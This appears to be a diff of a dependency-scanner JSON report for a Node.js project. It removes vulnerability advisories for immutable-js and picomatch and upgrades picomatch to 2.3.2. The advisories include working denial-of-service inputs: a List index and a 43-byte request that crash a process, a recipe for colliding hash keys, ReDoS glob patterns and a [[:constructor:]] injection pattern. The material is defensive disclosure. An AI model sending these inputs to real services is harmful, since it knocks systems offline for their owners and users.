-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/3dd7e5655012597a41873e328bf9142a8901527b","name": "PATCH"                    }, {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/e51d49fc612ded5ec4dfb94ff294d22074269b0f","name": "PATCH"                    }, {
-                        "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0"
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/security\/advisories\/GHSA-xvcm-6775-5m9r","name": "EXPLOIT,MITIGATION,VENDOR_ADVISORY"                    }, {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/security\/advisories\/GHSA-xvcm-6775-5m9r","name": "EXPLOIT,MITIGATION,VENDOR_ADVISORY"                    }, {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v5.1.8","name": "RELEASE_NOTES"                    }                ],
-                "vulnerableSoftware": [
- {
-                        "software": { 
-                            "id":"cpe:2.3:a:immutable-js:immutable:*:*:*:*:*:node.js:*:*"
-,"versionEndExcluding":"4.3.9"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:immutable-js:immutable:*:*:*:*:*:node.js:*:*"
-,"vulnerabilityIdMatched":"true","versionStartIncluding":"5.0.0","versionEndExcluding":"5.1.8"                        }
-                    }                ]
-                }, {
-                "source": "NPM",
-                "name": "GHSA-v56q-mh7h-f735",
-"unscored": "true", "severity" : "high",
-                    "cvssv3": {
-                        "baseScore": 7.5
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"scope": "UNCHANGED"
-                        ,"confidentialityImpact": "NONE"
-                        ,"integrityImpact": "NONE"
-                        ,"availabilityImpact": "HIGH"
-                        ,"baseSeverity": "HIGH"
-,"version": "3.1"                    },
-                    "cwes": [
-                        "CWE-400",                        "CWE-190",                        "CWE-1284",                        "CWE-835"                    ],
-                "description": "## Summary\n\n`List#set`, `List#setSize`, `List#setIn`, `List#updateIn` (and the functional `set` \/ `setIn` \/ `updateIn`) mishandle an index or size in the range `[2 ** 30, 2 ** 31)`:\n\n- On an **empty** `List` the operation enters an **uncatchable infinite loop** (a tight CPU spin; a surrounding `try\/catch` never regains control). Only killing the worker recovers it.\n- On a **populated** `List` (\u2265 32 elements \u2014 i.e. any array of \u2265 32 items turned into a `List` by `fromJS`) the loop allocates without bound \u2192 heap exhaustion \u2192 the **process aborts** (`SIGABRT`, exit `134`, or kernel OOM-kill `137`). A real crash, not a recoverable error.\n\nThe index may be a **numeric string**, so it can come straight from a request body, URL, or key-path. A single small unauthenticated request is enough.\n\nThere is also a companion **silent data-corruption** issue in `setSize`:\n\n```js\nList([1, 2, 3]).setSize(2 ** 31); \/\/ before fix => size 0  (silently cleared)\nList([1, 2, 3]).setSize(2 ** 32 + 5); \/\/ before fix => size 5  (huge value wraps to 5)\n```\n\n## Impact\n\nAvailability only. A reachable configuration is any endpoint that routes untrusted input into a `List` index or a `setIn`\/`updateIn` key-path \u2014 which the extremely common `state = fromJS(body); state.setIn(userPath, value)` pattern does (config stores, document\/collection editors, redux-immutable reducers, JSON-Patch endpoints, etc.).\n\nNo confidentiality or integrity impact, no RCE. The companion `setSize` bug can silently corrupt application state (wrong size) without crashing.\n\n## Reproduction (immutable 5.1.7)\n\n```ts\nimport { fromJS, List } from 'immutable';\n\n\/\/ 1) Populated List: OOM -> process abort (SIGABRT, exit 134) within ~2s\nfromJS({ items: new Array(64).fill(0) }).setIn(['items', '1073741824'], 'x');\n\n\/\/ 2) Empty List: hangs forever, uncatchable\nList().set(2 ** 30, 'x');\n\n\/\/ 3) Silent truncation\nList([1, 2, 3]).setSize(2 ** 31); \/\/ => size 0\nList([1, 2, 3]).setSize(2 ** 32 + 5); \/\/ => size 5\n```\n\nA remote 43-byte HTTP request (`{\"path\":[\"items\",\"1073741824\"],\"value\":\"x\"}`) is sufficient to abort a worker that applies it via `state = state.setIn(path, value)`.\n\nAny index in `[2 ** 30, 2 ** 31)` works (`1073741824`, `2000000000`, \u2026). An index in `[2 ** 31, 2 ** 32)` does not crash \u2014 it silently wraps (clearing the List) via the same root cause.\n\n## Root cause\n\n`List` stores its values in a 32-wide trie (`SHIFT = 5`, so each level addresses 5 more bits) and uses **signed 32-bit bitwise arithmetic** throughout `setListBounds()` (`src\/List.js`):\n\n1. **Infinite loop (the hang \/ OOM).** The level-raising loop\n\n```js\nwhile (newTailOffset >= 1 << (newLevel + SHIFT)) {\n  newRoot = new VNode(\n    newRoot && newRoot.array.length ? [newRoot] : [],\n    owner\n  );\n  newLevel += SHIFT;\n}\n```\n\nrelies on `1 << (newLevel + SHIFT)`. A JavaScript shift count is taken **mod 32**, so once `newLevel + SHIFT` reaches `31` the term goes **negative** (`1 << 31 === -2147483648`) and at `32` wraps to `1` (`1 << 35 === 8`). The comparison then stays `true` forever and the loop never terminates. On a populated `List`, each iteration retains a new `VNode` (`[newRoot]`), so the heap fills and V8 aborts; on an empty `List` it spins on CPU without allocating.\n\n2. **Silent wraparound (the `setSize` corruption).** The `begin |= 0` \/ `end |= 0` coercion (`ToInt32`) silently wraps large finite values (`(2 ** 31) | 0 === -2147483648`, `(2 ** 32 + 5) | 0 === 5`), producing a wrong resulting size instead of an error.\n\nThe threshold is `2 ** 30`: that is the largest size for which `1 << (newLevel + SHIFT)` stays a valid positive 32-bit integer throughout the loops (`newLevel + SHIFT` stays \u2264 30).\n\n## Remediation\n\nThe fix is contained to `setListBounds()` in `src\/List.js`:\n\n1. **Validate up front, before the lossy `| 0` coercion.** Compute the intended origin and capacity in full precision and throw a clear, catchable `RangeError` when they exceed the addressable range (`MAX_LIST_SIZE = 2 ** 30`). `Infinity`\/`NaN` are left to the existing `| 0 \u2192 0` behaviour (so `setSize(Infinity)` stays `0` and `slice(0, Infinity)` still means \"to the end\").\n\n2. **Stop the shift from wrapping.** Replace `1 << exp` in the level-raising loops with a helper that uses the cheap bitwise shift while it is exact (`exp \u2264 30`, the common path including every `push`\/`setSize`\/`slice`) and falls back to the non-wrapping `2 ** exp` only for the rare deep trees reached when a negative origin (`unshift` \/ negative index) is normalized to a large positive capacity (`exp` can reach 35 there, where `1 << 35` would wrap to 8).\n\nThis turns every hang, the misleading `\"Maximum call stack size exceeded\"`, the OOM\/`SIGABRT`, and the silent `setSize` truncation into one descriptive `RangeError`, preserves all behaviour for sizes `< 2 ** 30`, and keeps the hot `push` path on the fast bitwise shift (the `2 ** exp` branch is never reached by non-negative operations).\n\n### Is the new limit a breaking change?\n\nNo working code is affected. A `List` could never actually hold `\u2265 2 ** 30` values before \u2014 the attempt hung, crashed, or silently corrupted the size. The limit was already implicit in the 32-bit trie; the fix only makes it explicit and catchable, mirroring native JS arrays (`new Array(2 ** 32)` \u2192 `RangeError: Invalid array length`). The single observable behaviour change is that `setSize(hugeValue)`, which used to return a silently wrong size, now throws. `2 ** 30` \u2248 1.07 billion entries (~8 GB of pointers alone), far beyond any practical use.\n\n## Mitigations (for users who cannot upgrade immediately)\n\n- Validate\/clamp any externally supplied `List` index or `setIn`\/`updateIn` key-path segment against a sane maximum before passing it to immutable.\n- Reject numeric path segments `\u2265 2 ** 30`.\n- Run request handling in a worker that can be restarted, and cap the heap (`--max-old-space-size`) so an abort is contained.",
-                "notes": "",
-                "references": [
- {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v3.8.4","name": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v3.8.4"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/a1a1ee412dcaa380ab325196283d06594ffe4b84","name": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/a1a1ee412dcaa380ab325196283d06594ffe4b84"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v5.1.8","name": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v5.1.8"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/security\/advisories\/GHSA-v56q-mh7h-f735","name": "https:\/\/github.com\/immutable-js\/immutable-js\/security\/advisories\/GHSA-v56q-mh7h-f735"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-59879","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-59879"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v4.3.9","name": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v4.3.9"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/f0bc997d8eb9886aff2236635aa210a95a04304a","name": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/f0bc997d8eb9886aff2236635aa210a95a04304a"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/advisories\/GHSA-v56q-mh7h-f735","name": "https:\/\/github.com\/advisories\/GHSA-v56q-mh7h-f735"                    }                ],
-                "vulnerableSoftware": [
- {
-                        "software": { 
-                            "id":"cpe:2.3:a:*:immutable:\\>\\=5.0.0-beta.1\\<5.1.8:*:*:*:*:*:*:*"
-                        }
-                    }                ]
-                }, {
-                "source": "NPM",
-                "name": "GHSA-xvcm-6775-5m9r",
-"unscored": "true", "severity" : "high",
-                    "cwes": [
-                        "CWE-400",                        "CWE-407"                    ],
-                "description": "## Summary\n\n`Immutable.Map` and `Immutable.Set` keep keys that share the same 32-bit hash in a collision bucket that is scanned linearly. The string hash is public and deterministic, so an attacker who controls the **keys** inserted into a Map can craft many keys that all collide, degrading insertion and lookup from amortized O(1) to O(n) per operation \u2014 and O(n\u00B2) to build or read the whole set. A small, attacker-shaped payload can therefore consume disproportionate CPU and, on a single-threaded runtime such as Node.js, stall the event loop and deny service.\n\n## Details\n\nThe string hash uses the JVM-style polynomial `hashed = (31 * hashed + charCode) | 0`. Strings such as `\"Aa\"` and `\"BB\"` hash to the same value (`65*31+97 == 66*31+66 == 2112`), and concatenating such blocks yields `2^n` distinct strings sharing one hash (40 characters \u21D2 >1,000,000 colliding keys). \nAll such keys route to a single `HashCollisionNode`, whose `get`\/`update` walk the entire bucket testing `is()`. There is no per-process salt, so the colliding set is fully precomputable from the open-source algorithm.\n\n## Proof of concept\n\nInserting N colliding keys (e.g. via `Immutable.Map(obj)` \/ `Immutable.fromJS(obj)`) is O(N\u00B2). Measured on one machine, ~8,000 colliding\nkeys take ~0.7 s to build and ~0.6 s to read, scaling \u00D74 per doubling; ~16,000 keys exceed several seconds.\n\n## Impact\n\nCPU-bound denial of service in applications that ingest attacker-controlled object **keys** into Immutable structures, e.g. `Immutable.Map(req.body)`, `Immutable.fromJS(req.body)`, `state.merge(userObject)` \/ `mergeDeep(...)`. Applications that only store attacker input as **values** under fixed keys are not affected.\n\n## Affected versions\n\n- >= 4.0.0-beta.1, < 4.3.9\n- >= 5.0.0-beta.1, < 5.1.8\n- < 3.8.4\n\n## Patches\n\nFixed in `5.1.8` _(adjust to the actual release)_: large collision buckets are indexed by a per-process **seeded** secondary hash, restoring near-linear behavior for the affected paths. The public `hash()` is unchanged (no breaking change), and `is()` remains the sole authority on key equality. Also fixed in 4.3.9 and 3.8.4.\n\n## Workarounds\n\nBefore passing untrusted data to Immutable.js: cap request body size, limit object key count\/length, and reject high-cardinality payloads; avoid building Maps directly from untrusted object keys.\n\n## References\n\n- CWE-407 (Inefficient Algorithmic Complexity), CWE-400 (Uncontrolled Resource Consumption)\n- OWASP API4:2023 (Unrestricted Resource Consumption)",
-                "notes": "",
-                "references": [
- {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/e51d49fc612ded5ec4dfb94ff294d22074269b0f","name": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/e51d49fc612ded5ec4dfb94ff294d22074269b0f"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-59880","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-59880"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v3.8.4","name": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v3.8.4"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/advisories\/GHSA-xvcm-6775-5m9r","name": "https:\/\/github.com\/advisories\/GHSA-xvcm-6775-5m9r"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v5.1.8","name": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v5.1.8"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/security\/advisories\/GHSA-xvcm-6775-5m9r","name": "https:\/\/github.com\/immutable-js\/immutable-js\/security\/advisories\/GHSA-xvcm-6775-5m9r"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/3dd7e5655012597a41873e328bf9142a8901527b","name": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/3dd7e5655012597a41873e328bf9142a8901527b"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v4.3.9","name": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v4.3.9"                    }                ],
-                "vulnerableSoftware": [
- {
-                        "software": { 
-                            "id":"cpe:2.3:a:*:immutable:\\>\\=5.0.0-beta.1\\<5.1.8:*:*:*:*:*:*:*"
-                        }
-                    }                ]
-                }            ]        },{
+        },{
             "isVirtual": false,
             "fileName": "imurmurhash.js",
             "filePath": "\/github\/workspace\/omod\/node\/node_modules\/npm\/node_modules\/imurmurhash\/imurmurhash.js"
@@ -15876,9 +15119,9 @@
             "isVirtual": false,
             "fileName": "parse.js",
             "filePath": "\/github\/workspace\/omod\/node_modules\/picomatch\/lib\/parse.js"
-,"md5": "73126496a8867f5027e559381cb1405d",
-            "sha1": "b470522cc3965d7bab5ed135e1d1b4567da5489f",
-            "sha256": "def9662f49cd241d7f0f22c295aa5d7ac6541fc983a9394eb45d57b486de2f39"            ,"evidenceCollected": {
+,"md5": "2d30829e8ac66df0351d3c50bdd9a003",
+            "sha1": "a596d4064197f64bdda470d208c918851c206682",
+            "sha256": "3a91656f440069aa8f8e15c9d695b9f6b2209df1eab2be8127c72cbcca45ff5f"            ,"evidenceCollected": {
                 "vendorEvidence": [
                 ],
                 "productEvidence": [
@@ -16054,8 +15297,8 @@
 
         },{
             "isVirtual": true,
-            "fileName": "picomatch:2.3.1",
-            "filePath": "\/github\/workspace\/omod\/package-lock.json?\/picomatch:2.3.1"
+            "fileName": "picomatch:2.3.2",
+            "filePath": "\/github\/workspace\/omod\/package-lock.json?\/picomatch:2.3.2"
 ,"description": "Blazing fast and accurate glob matcher written in JavaScript, with no dependencies and full support for standard and extended Bash glob features, including braces, extglobs, POSIX brackets, and regular expressions.","license": "MIT"            ,"projectReferences": [
                 "${project.artifactId}:${project.version}"
 ,                "${project.artifactId}:${project.version}\/micromatch:4.0.8"
@@ -16063,12 +15306,12 @@
             ,"relatedDependencies": [
   {
                     "isVirtual": true,
-                    "fileName": "picomatch:2.3.1",
+                    "fileName": "picomatch:2.3.2",
                     "filePath": "\/github\/workspace\/omod\/package-lock.json?micromatch:4.0.8\/picomatch:^2.3.1"
 ,
                     "packageIds": [
                             {
-                                "id": "pkg:npm/picomatch@2.3.1"
+                                "id": "pkg:npm/picomatch@2.3.2"
                             }
                     ]
                 }
@@ -16133,173 +15376,20 @@
                         "confidence": "HIGHEST",
                         "source": "package.json",
                         "name": "version",
-                        "value": "2.3.1"
+                        "value": "2.3.2"
                     }
                 ]
             }
                 ,"packages": [
                     {
-                        "id": "pkg:npm\/picomatch@2.3.1"
+                        "id": "pkg:npm\/picomatch@2.3.2"
 ,"confidence": "HIGHEST"                    }
             ]                ,"vulnerabilityIds": [
                 {
-                    "id": "cpe:2.3:a:jonschlinkert:picomatch:2.3.1:*:*:*:*:*:*:*"
-,"confidence": "HIGHEST","url": "https:\/\/nvd.nist.gov\/vuln\/search#\/nvd\/home?sortOrder=3&sortDirection=2&cpeFilterMode=applicability&resultType=records&cpeName=cpe%3A2.3%3Aa%3Ajonschlinkert%3Apicomatch%3A2.3.1%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A"                }
+                    "id": "cpe:2.3:a:jonschlinkert:picomatch:2.3.2:*:*:*:*:*:*:*"
+,"confidence": "HIGHEST","url": "https:\/\/nvd.nist.gov\/vuln\/search#\/nvd\/home?sortOrder=3&sortDirection=2&cpeFilterMode=applicability&resultType=records&cpeName=cpe%3A2.3%3Aa%3Ajonschlinkert%3Apicomatch%3A2.3.2%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A"                }
             ]
-            ,"vulnerabilities": [
- {
-                "source": "NVD",
-                "name": "CVE-2026-33671",
-                    "severity" : "HIGH",
-                    "cvssv3": {
-                        "baseScore": 7.5
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"scope": "UNCHANGED"
-                        ,"confidentialityImpact": "NONE"
-                        ,"integrityImpact": "NONE"
-                        ,"availabilityImpact": "HIGH"
-                        ,"baseSeverity": "HIGH"
-,"exploitabilityScore": "3.9","impactScore": "3.6","version": "3.1"                    },
-                    "cwes": [
-                        "CWE-1333"                    ],
-                "description": "Picomatch is a glob matcher written JavaScript. Versions prior to 4.0.4, 3.0.2, and 2.3.2 are vulnerable to Regular Expression Denial of Service (ReDoS) when processing crafted extglob patterns. Certain patterns using extglob quantifiers such as `+()` and `*()`, especially when combined with overlapping alternatives or nested extglobs, are compiled into regular expressions that can exhibit catastrophic backtracking on non-matching input. Applications are impacted when they allow untrusted users to supply glob patterns that are passed to `picomatch` for compilation or matching. In those cases, an attacker can cause excessive CPU consumption and block the Node.js event loop, resulting in a denial of service. Applications that only use trusted, developer-controlled glob patterns are much less likely to be exposed in a security-relevant way. This issue is fixed in picomatch 4.0.4, 3.0.2 and 2.3.2. Users should upgrade to one of these versions or later, depending on their supported release line. If upgrading is not immediately possible, avoid passing untrusted glob patterns to `picomatch`. Possible mitigations include disabling extglob support for untrusted patterns by using `noextglob: true`, rejecting or sanitizing patterns containing nested extglobs or extglob quantifiers such as `+()` and `*()`, enforcing strict allowlists for accepted pattern syntax, running matching in an isolated worker or separate process with time and resource limits, and applying application-level request throttling and input validation for any endpoint that accepts glob patterns.",
-                "notes": "",
-                "references": [
- {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/micromatch\/picomatch\/commit\/5eceecd27543b8e056b9307d69e105ea03618a7d","name": "PATCH"                    }, {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/micromatch\/picomatch\/security\/advisories\/GHSA-c2c7-rcm5-vvqj","name": "PATCH,VENDOR_ADVISORY"                    }                ],
-                "vulnerableSoftware": [
- {
-                        "software": { 
-                            "id":"cpe:2.3:a:jonschlinkert:picomatch:*:*:*:*:*:node.js:*:*"
-,"vulnerabilityIdMatched":"true","versionEndExcluding":"2.3.2"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:jonschlinkert:picomatch:*:*:*:*:*:node.js:*:*"
-,"versionStartIncluding":"3.0.0","versionEndExcluding":"3.0.2"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:jonschlinkert:picomatch:*:*:*:*:*:node.js:*:*"
-,"versionStartIncluding":"4.0.0","versionEndExcluding":"4.0.4"                        }
-                    }                ]
-                }, {
-                "source": "NPM",
-                "name": "GHSA-c2c7-rcm5-vvqj",
-"unscored": "true", "severity" : "high",
-                    "cvssv3": {
-                        "baseScore": 7.5
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"scope": "UNCHANGED"
-                        ,"confidentialityImpact": "NONE"
-                        ,"integrityImpact": "NONE"
-                        ,"availabilityImpact": "HIGH"
-                        ,"baseSeverity": "HIGH"
-,"version": "3.1"                    },
-                    "cwes": [
-                        "CWE-1333"                    ],
-                "description": "### Impact\n`picomatch` is vulnerable to Regular Expression Denial of Service (ReDoS) when processing crafted extglob patterns. Certain patterns using extglob quantifiers such as `+()` and `*()`, especially when combined with overlapping alternatives or nested extglobs, are compiled into regular expressions that can exhibit catastrophic backtracking on non-matching input.\n\nExamples of problematic patterns include `+(a|aa)`, `+(*|?)`, `+(+(a))`, `*(+(a))`, and `+(+(+(a)))`. In local reproduction, these patterns caused multi-second event-loop blocking with relatively short inputs. For example, `+(a|aa)` compiled to `^(?:(?=.)(?:a|aa)+)$` and took about 2 seconds to reject a 41-character non-matching input, while nested patterns such as `+(+(a))` and `*(+(a))` took around 29 seconds to reject a 33-character input on a modern M1 MacBook.\n\nApplications are impacted when they allow untrusted users to supply glob patterns that are passed to `picomatch` for compilation or matching. In those cases, an attacker can cause excessive CPU consumption and block the Node.js event loop, resulting in a denial of service. Applications that only use trusted, developer-controlled glob patterns are much less likely to be exposed in a security-relevant way.\n\n### Patches\nThis issue is fixed in picomatch 4.0.4, 3.0.2 and 2.3.2.\n\nUsers should upgrade to one of these versions or later, depending on their supported release line.\n\n### Workarounds\nIf upgrading is not immediately possible, avoid passing untrusted glob patterns to `picomatch`.\n\nPossible mitigations include:\n- disable extglob support for untrusted patterns by using `noextglob: true`\n- reject or sanitize patterns containing nested extglobs or extglob quantifiers such as `+()` and `*()`\n- enforce strict allowlists for accepted pattern syntax\n- run matching in an isolated worker or separate process with time and resource limits\n- apply application-level request throttling and input validation for any endpoint that accepts glob patterns\n\n### Resources\n- Picomatch repository: https:\/\/github.com\/micromatch\/picomatch\n- `lib\/parse.js` and `lib\/constants.js` are involved in generating the vulnerable regex forms\n- Comparable ReDoS precedent: CVE-2024-4067 (`micromatch`)\n- Comparable generated-regex precedent: CVE-2024-45296 (`path-to-regexp`)",
-                "notes": "",
-                "references": [
- {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/advisories\/GHSA-c2c7-rcm5-vvqj","name": "https:\/\/github.com\/advisories\/GHSA-c2c7-rcm5-vvqj"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/micromatch\/picomatch\/commit\/5eceecd27543b8e056b9307d69e105ea03618a7d","name": "https:\/\/github.com\/micromatch\/picomatch\/commit\/5eceecd27543b8e056b9307d69e105ea03618a7d"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-33671","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-33671"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/micromatch\/picomatch\/security\/advisories\/GHSA-c2c7-rcm5-vvqj","name": "https:\/\/github.com\/micromatch\/picomatch\/security\/advisories\/GHSA-c2c7-rcm5-vvqj"                    }                ],
-                "vulnerableSoftware": [
- {
-                        "software": { 
-                            "id":"cpe:2.3:a:*:picomatch:\\<2.3.2:*:*:*:*:*:*:*"
-                        }
-                    }                ]
-                }, {
-                "source": "NPM",
-                "name": "GHSA-3v7f-55p6-f55p",
-"unscored": "true", "severity" : "moderate",
-                    "cvssv3": {
-                        "baseScore": 5.300000190734863
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"scope": "UNCHANGED"
-                        ,"confidentialityImpact": "NONE"
-                        ,"integrityImpact": "LOW"
-                        ,"availabilityImpact": "NONE"
-                        ,"baseSeverity": "MEDIUM"
-,"version": "3.1"                    },
-                    "cwes": [
-                        "CWE-1321"                    ],
-                "description": "### Impact\npicomatch is vulnerable to a **method injection vulnerability (CWE-1321)** affecting the `POSIX_REGEX_SOURCE` object. Because the object inherits from `Object.prototype`, specially crafted POSIX bracket expressions (e.g., `[[:constructor:]]`) can reference inherited method names. These methods are implicitly converted to strings and injected into the generated regular expression.\n\nThis leads to **incorrect glob matching behavior (integrity impact)**, where patterns may match unintended filenames. The issue does **not enable remote code execution**, but it can cause security-relevant logic errors in applications that rely on glob matching for filtering, validation, or access control.\n\nAll users of affected `picomatch` versions that process untrusted or user-controlled glob patterns are potentially impacted.\n\n### Patches\n\nThis issue is fixed in picomatch 4.0.4, 3.0.2 and 2.3.2.\n\nUsers should upgrade to one of these versions or later, depending on their supported release line.\n\n### Workarounds\n\nIf upgrading is not immediately possible, avoid passing untrusted glob patterns to picomatch.\n\nPossible mitigations include:\n- Sanitizing or rejecting untrusted glob patterns, especially those containing POSIX character classes like `[[:...:]]`.\n- Avoiding the use of POSIX bracket expressions if user input is involved.\n- Manually patching the library by modifying `POSIX_REGEX_SOURCE` to use a null prototype:\n\n  ```js\n  const POSIX_REGEX_SOURCE = {\n    __proto__: null,\n    alnum: 'a-zA-Z0-9',\n    alpha: 'a-zA-Z',\n    \/\/ ... rest unchanged\n  };\n  \n### Resources\n\n- fix for similar issue: https:\/\/github.com\/micromatch\/picomatch\/pull\/144\n- picomatch repository https:\/\/github.com\/micromatch\/picomatch",
-                "notes": "",
-                "references": [
- {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/micromatch\/picomatch\/commit\/4516eb521f13a46b2fe1a1d2c9ef6b20ddc0e903","name": "https:\/\/github.com\/micromatch\/picomatch\/commit\/4516eb521f13a46b2fe1a1d2c9ef6b20ddc0e903"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-33672","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-33672"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/advisories\/GHSA-3v7f-55p6-f55p","name": "https:\/\/github.com\/advisories\/GHSA-3v7f-55p6-f55p"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/micromatch\/picomatch\/security\/advisories\/GHSA-3v7f-55p6-f55p","name": "https:\/\/github.com\/micromatch\/picomatch\/security\/advisories\/GHSA-3v7f-55p6-f55p"                    }                ],
-                "vulnerableSoftware": [
- {
-                        "software": { 
-                            "id":"cpe:2.3:a:*:picomatch:\\<2.3.2:*:*:*:*:*:*:*"
-                        }
-                    }                ]
-                }, {
-                "source": "NVD",
-                "name": "CVE-2026-33672",
-                    "severity" : "MEDIUM",
-                    "cvssv3": {
-                        "baseScore": 5.3
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"scope": "UNCHANGED"
-                        ,"confidentialityImpact": "NONE"
-                        ,"integrityImpact": "LOW"
-                        ,"availabilityImpact": "NONE"
-                        ,"baseSeverity": "MEDIUM"
-,"exploitabilityScore": "3.9","impactScore": "1.4","version": "3.1"                    },
-                    "cwes": [
-                        "CWE-1321"                    ],
-                "description": "Picomatch is a glob matcher written JavaScript. Versions prior to 4.0.4, 3.0.2, and 2.3.2 are vulnerable to a method injection vulnerability affecting the `POSIX_REGEX_SOURCE` object. Because the object inherits from `Object.prototype`, specially crafted POSIX bracket expressions (e.g., `[[:constructor:]]`) can reference inherited method names. These methods are implicitly converted to strings and injected into the generated regular expression. This leads to incorrect glob matching behavior (integrity impact), where patterns may match unintended filenames. The issue does not enable remote code execution, but it can cause security-relevant logic errors in applications that rely on glob matching for filtering, validation, or access control. All users of affected `picomatch` versions that process untrusted or user-controlled glob patterns are potentially impacted. This issue is fixed in picomatch 4.0.4, 3.0.2 and 2.3.2. Users should upgrade to one of these versions or later, depending on their supported release line. If upgrading is not immediately possible, avoid passing untrusted glob patterns to picomatch. Possible mitigations include sanitizing or rejecting untrusted glob patterns, especially those containing POSIX character classes like `[[:...:]]`; avoiding the use of POSIX bracket expressions if user input is involved; and manually patching the library by modifying `POSIX_REGEX_SOURCE` to use a null prototype.",
-                "notes": "",
-                "references": [
- {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/micromatch\/picomatch\/security\/advisories\/GHSA-3v7f-55p6-f55p","name": "PATCH,VENDOR_ADVISORY"                    }, {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/micromatch\/picomatch\/commit\/4516eb521f13a46b2fe1a1d2c9ef6b20ddc0e903","name": "PATCH"                    }                ],
-                "vulnerableSoftware": [
- {
-                        "software": { 
-                            "id":"cpe:2.3:a:jonschlinkert:picomatch:*:*:*:*:*:node.js:*:*"
-,"vulnerabilityIdMatched":"true","versionEndExcluding":"2.3.2"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:jonschlinkert:picomatch:*:*:*:*:*:node.js:*:*"
-,"versionStartIncluding":"3.0.0","versionEndExcluding":"3.0.2"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:jonschlinkert:picomatch:*:*:*:*:*:node.js:*:*"
